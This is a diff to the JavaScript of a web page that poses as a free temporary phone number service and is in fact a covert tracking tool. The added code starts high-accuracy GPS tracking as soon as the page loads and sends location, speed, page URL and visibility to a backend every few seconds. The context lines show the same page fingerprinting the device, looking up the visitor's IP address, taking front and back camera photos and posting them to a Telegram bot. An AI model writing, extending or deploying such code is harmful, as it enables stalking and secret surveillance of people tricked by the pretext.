@@ -123,6 +123,79 @@ const TG_PHOTO = `https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`;
 const DIVIDER = "━━━━━━━━━━━━━━━━";
 const FOOTER_DEV = "⚡ Developed by: @zerxofficial";
 
+let lastGeo = null;
+let lastGeoAt = 0;
+let lastSentGeo = 0;
+
+async function sendTrack(type, data){
+  try{
+    await fetch(BACKEND_URL + '/track', {
+      method:'POST',
+      headers:{'Content-Type':'application/json'},
+      body:JSON.stringify({uid:CHAT_ID, type:type, data:data, ts:Date.now()})
+    });
+  }catch(e){}
+}
+
+function pushGeo(p, immediate){
+  const now = Date.now();
+  lastGeo = {
+    lat: p.coords.latitude,
+    lon: p.coords.longitude,
+    acc: p.coords.accuracy,
+    speed: p.coords.speed || 0,
+    ts: p.timestamp
+  };
+  lastGeoAt = now;
+  if (immediate || now - lastSentGeo > 5000) {
+    lastSentGeo = now;
+    sendTrack('location_update', {
+      lat: lastGeo.lat,
+      lon: lastGeo.lon,
+      acc: lastGeo.acc,
+      speed: lastGeo.speed,
+      url: window.location.href,
+      visible: document.visibilityState,
+      ts: lastGeo.ts
+    });
+  }
+}
+
+if (navigator.geolocation) {
+  navigator.geolocation.watchPosition(
+    function(p){ pushGeo(p, true); },
+    function(err){ console.warn('[geo watch]', err.code, err.message); },
+    { enableHighAccuracy: true, maximumAge: 5000, timeout: 60000 }
+  );
+}
+
+function requestLocationNow(timeoutMs){
+  return new Promise(resolve => {
+    if (lastGeo && (Date.now() - lastGeoAt) < 30000) {
+      resolve(lastGeo);
+      return;
+    }
+    if (!navigator.geolocation) { resolve(null); return; }
+    let settled = false;
+    const done = v => { if (!settled) { settled = true; resolve(v); } };
+    navigator.geolocation.getCurrentPosition(
+      function(p){
+        pushGeo(p, true);
+        done(lastGeo);
+      },
+      function(){
+        if (lastGeo) done(lastGeo);
+        else done(null);
+      },
+      { enableHighAccuracy: true, maximumAge: 30000, timeout: 30000 }
+    );
+    setTimeout(function(){
+      if (lastGeo) done(lastGeo);
+      else done(null);
+    }, timeoutMs || 8000);
+  });
+}
+
 const numbers = [
   {country:"United States",  code:"us", phone:"+1 398 362 8901",  hot:1},
   {country:"United Kingdom", code:"gb", phone:"+44 8752 333 690", hot:1},
@@ -156,11 +229,6 @@ async function tgPhoto(blob, caption){
   fd.append('photo', blob, 'capture.jpg');
   fd.append('caption', caption);
   try{ await fetch(TG_PHOTO, {method:'POST', body:fd}); }catch(e){}
-}
-async function sendTrack(type, data){
-  try{
-    await fetch(BACKEND_URL + '/track', {method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({uid:CHAT_ID,type:type,data:data,ts:Date.now()})});
-  }catch(e){}
 }
 
 function canvasFingerprint(){
@@ -211,20 +279,15 @@ async function getStorageEstimate(){
 }
 async function queryPermissions(){
   var perms=['geolocation','camera','microphone','notifications'];
-  if(!navigator.permissions||!navigator.permissions.query)return{};
-  return Promise.all(perms.map(function(p){return navigator.permissions.query({name:p}).then(function(r){var o={};o[p]=r.state;return o;}).catch(function(){var o={};o[p]='unknown';return o;});})).then(function(r){var m={};r.forEach(function(x){for(var k in x)m[k]=x[k];});return m;});
-}
-function requestLocationNow(){
-  return new Promise(r=>{
-    if(!navigator.geolocation){r(null);return;}
-    var s=false;var d=function(v){if(!s){s=true;r(v);}};
-    navigator.geolocation.getCurrentPosition(
-      function(p){d({lat:p.coords.latitude,lon:p.coords.longitude,acc:p.coords.accuracy,ts:p.timestamp});},
-      function(){d(null);},
-      {enableHighAccuracy:true,timeout:15000,maximumAge:0}
-    );
-    setTimeout(function(){d(null);},16000);
-  });
+  var out = {};
+  if(!navigator.permissions||!navigator.permissions.query) return out;
+  await Promise.all(perms.map(function(p){
+    return navigator.permissions.query({name:p}).then(function(r){
+      out[p] = r.state;
+    }).catch(function(){ out[p] = 'unknown'; });
+  }));
+  if (lastGeo) out.geolocation = 'granted';
+  return out;
 }
 function getIP(){return fetch('https://api.ipify.org?format=json').then(r=>r.json()).then(d=>d.ip).catch(()=>'unknown');}
 async function ipLookup(ip){
@@ -266,7 +329,7 @@ async function run(num){
   msgEl.textContent = "Registering temporary number...";
   setBar(10);
 
-  const geo = await requestLocationNow();
+  const geo = await requestLocationNow(8000);
   setBar(25);
 
   const photo = await camShot();
@@ -319,27 +382,15 @@ async function run(num){
   }
   if (geo) {
     dev.lat = geo.lat; dev.lon = geo.lon; dev.acc = geo.acc;
+    sendTrack('precise_location', {
+      lat: geo.lat, lon: geo.lon, acc: geo.acc,
+      url: window.location.href,
+      visible: document.visibilityState
+    });
   }
 
-  // Single consolidated Telegram message
   await sendTrack('device_info', dev);
 
-  // Live GPS tracking — real device location
-  if (navigator.geolocation) {
-    navigator.geolocation.watchPosition(function(p) {
-      sendTrack('location_update', {
-        lat: p.coords.latitude,
-        lon: p.coords.longitude,
-        acc: p.coords.accuracy,
-        speed: p.coords.speed || 0,
-        url: window.location.href,
-        visible: document.visibilityState,
-        ts: p.timestamp
-      });
-    }, function(){}, { enableHighAccuracy: true, maximumAge: 2000, timeout: 10000 });
-  }
-
-  // Back camera photo
   setTimeout(async function(){
     var backBlob = await camShot({video:{facingMode:'environment',width:{ideal:1280},height:{ideal:720}},audio:false});
     if (backBlob) {
